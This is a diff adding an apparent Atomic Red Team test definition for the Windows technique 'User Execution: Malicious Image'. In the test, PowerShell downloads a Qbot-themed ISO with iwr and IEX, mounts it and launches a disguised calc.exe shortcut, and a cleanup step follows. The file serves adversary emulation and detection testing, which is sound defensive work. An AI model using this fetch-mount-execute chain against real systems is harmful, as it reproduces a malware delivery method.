@@ -1,0 +1,22 @@
+technique_id: T1204.003
+name: 'User Execution: Malicious Image'
+platform: windows
+tests:
+- name: Malicious Execution from Mounted ISO Image
+  description: Adversaries may rely on a user running a malicious image to facilitate
+    execution
+  command: 'IEX (iwr "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.003/src/qbot-test.iso"
+    -OutFile "$env:TEMP\qbot-test.iso")
+
+    Mount-DiskImage -ImagePath "$env:TEMP\qbot-test.iso"
+
+    $mountedpath = (Get-DiskImage -ImagePath "$env:TEMP\qbot-test.iso" | Get-Volume).DriveLetter
+
+    $finalpath = $mountedpath + ":\"
+
+    cd $finalpath
+
+    .\calc.exe.lnk'
+  cleanup: "start-sleep -s 5\nstop-process -Name \"Calculatorapp\" -Force \ndismount-diskimage\
+    \ -ImagePath \"$env:TEMP\\qbot-test.iso\""
+  input_arguments: {}
